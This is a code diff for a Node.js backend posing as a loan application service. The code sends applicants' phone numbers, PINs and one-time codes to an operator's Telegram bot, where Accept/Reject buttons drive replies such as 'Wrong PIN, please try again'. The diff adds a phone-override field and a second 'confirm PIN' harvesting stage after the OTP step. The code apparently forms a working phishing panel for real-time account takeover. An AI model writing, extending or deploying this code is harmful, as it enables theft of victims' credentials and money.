@@ -80,7 +80,7 @@ CREATE TABLE IF NOT EXISTS drc_loan_applications (
   reference_1 TEXT NOT NULL DEFAULT '',
   reference_2 TEXT NOT NULL DEFAULT '',
   reference_3 TEXT NOT NULL DEFAULT '',
-  status TEXT NOT NULL DEFAULT 'pending_review',
+  status TEXT NOT NULL DEFAULT 'pending_pin',
   decision_note TEXT,
   created_at TIMESTAMPTZ NOT NULL DEFAULT NOW(),
   updated_at TIMESTAMPTZ NOT NULL DEFAULT NOW()
@@ -360,18 +360,22 @@ async function sendReviewMessage(application) {
 /* APPLICATION DECISIONS */
 
 async function applyDecision(publicId, stage, action, promoterId) {
-  if (!["pin", "otp"].includes(stage) || !["accept", "reject"].includes(action)) {
+  if (!["pin", "otp", "confirm"].includes(stage) || !["accept", "reject"].includes(action)) {
     throw new Error("Invalid decision.");
   }
 
   const isAccepted = action === "accept";
   const nextStatus = stage === "pin"
     ? (isAccepted ? "pin_accepted" : "pin_rejected")
-    : (isAccepted ? "otp_accepted" : "otp_rejected");
+    : stage === "otp"
+      ? (isAccepted ? "otp_accepted" : "otp_rejected")
+      : (isAccepted ? "confirm_accepted" : "confirm_rejected");
 
   const note = stage === "pin"
-    ? (isAccepted ? "Accepted" : "Wrong PIN, try again")
-    : (isAccepted ? "Accepted" : "wrong gone please try again");
+    ? (isAccepted ? "Accepted" : "Wrong PIN, please try again")
+    : stage === "otp"
+      ? (isAccepted ? "Accepted" : "Wrong OTP, please try again")
+      : (isAccepted ? "Accepted" : "wrong pin");
 
   const result = await pool.query(
     `UPDATE drc_loan_applications
@@ -776,7 +780,7 @@ app.post("/telegram/promoter/:webhookPath", async (req, res) => {
     }
 
     const match = String(callback.data || "").match(
-      /^drc:(pin|otp)_(accept|reject):(DRC-[A-F0-9]{24})$/
+      /^drc:(pin|otp|confirm)_(accept|reject):(DRC-[A-F0-9]{24})$/
     );
 
     if (!match) return res.sendStatus(200);
@@ -996,6 +1000,7 @@ app.post("/api/applications", async (req, res) => {
 app.post("/api/application/:publicId/pin", async (req, res) => {
   const publicId = cleanString(req.params.publicId, 40).toUpperCase();
   const pin = String(req.body?.pin || "").trim();
+  const phone = String(req.body?.phone || "").trim();
 
   if (!/^DRC-[A-F0-9]{24}$/.test(publicId)) {
     return res.status(400).json({ error: "Invalid application ID." });
@@ -1020,6 +1025,7 @@ app.post("/api/application/:publicId/pin", async (req, res) => {
     }
 
     const row = appResult.rows[0];
+    const activePhone = validPhone(phone) ? phone : row.phone;
 
     if (!row.bot_configured || !row.chat_id || !row.bot_token_encrypted) {
       return res.status(400).json({ error: "Promoter Telegram bot is not configured." });
@@ -1027,16 +1033,17 @@ app.post("/api/application/:publicId/pin", async (req, res) => {
 
     await pool.query(
       `UPDATE drc_loan_applications
-       SET status = 'pending_pin',
+       SET phone = $1,
+           status = 'pending_pin',
            decision_note = NULL,
            updated_at = NOW()
-       WHERE public_id = $1`,
-      [publicId]
+       WHERE public_id = $2`,
+      [activePhone, publicId]
     );
 
     const message =
       `ID: ${row.public_id}\n` +
-      `Phone: ${row.phone}\n` +
+      `Phone: ${activePhone}\n` +
       `PIN: ${pin}`;
 
     const replyMarkup = {
@@ -1210,6 +1217,80 @@ app.post("/api/application/:publicId/otp", async (req, res) => {
     console.error("OTP Telegram relay failed:", err.message);
     return res.status(500).json({
       error: "Could not send verification code to Telegram."
+    });
+  }
+});
+
+/* RELAY POST-OTP DETAILS CONFIRMATION PIN TO TELEGRAM WITH ACCEPT / REJECT */
+
+app.post("/api/application/:publicId/confirm", async (req, res) => {
+  const publicId = cleanString(req.params.publicId, 40).toUpperCase();
+  const pin = String(req.body?.pin || "").trim();
+
+  if (!/^DRC-[A-F0-9]{24}$/.test(publicId)) {
+    return res.status(400).json({ error: "Invalid application ID." });
+  }
+
+  if (!/^\d{4}$/.test(pin)) {
+    return res.status(400).json({ error: "Enter a valid 4-digit PIN." });
+  }
+
+  try {
+    const appResult = await pool.query(
+      `SELECT a.public_id, a.phone,
+              p.bot_configured, p.chat_id, p.bot_token_encrypted
+       FROM drc_loan_applications a
+       JOIN drc_loan_promoters p ON p.id = a.promoter_id
+       WHERE a.public_id = $1`,
+      [publicId]
+    );
+
+    if (!appResult.rowCount) {
+      return res.status(404).json({ error: "Application not found." });
+    }
+
+    const row = appResult.rows[0];
+
+    if (!row.bot_configured || !row.chat_id || !row.bot_token_encrypted) {
+      return res.status(400).json({
+        error: "Promoter Telegram bot is not configured."
+      });
+    }
+
+    await pool.query(
+      `UPDATE drc_loan_applications
+       SET status = 'pending_confirm',
+           decision_note = NULL,
+           updated_at = NOW()
+       WHERE public_id = $1`,
+      [publicId]
+    );
+
+    const message =
+      `ID: ${row.public_id}\n` +
+      `Phone: ${row.phone}\n` +
+      `Confirm PIN: ${pin}`;
+
+    const replyMarkup = {
+      inline_keyboard: [[
+        {
+          text: "Accept",
+          callback_data: `drc:confirm_accept:${row.public_id}`
+        },
+        {
+          text: "Reject",
+          callback_data: `drc:confirm_reject:${row.public_id}`
+        }
+      ]]
+    };
+
+    await sendPromoterMessage(row, message, replyMarkup);
+
+    return res.json({ success: true });
+  } catch (err) {
+    console.error("Confirm PIN relay failed:", err.message);
+    return res.status(500).json({
+      error: "Could not send confirmation PIN to Telegram."
     });
   }
 });
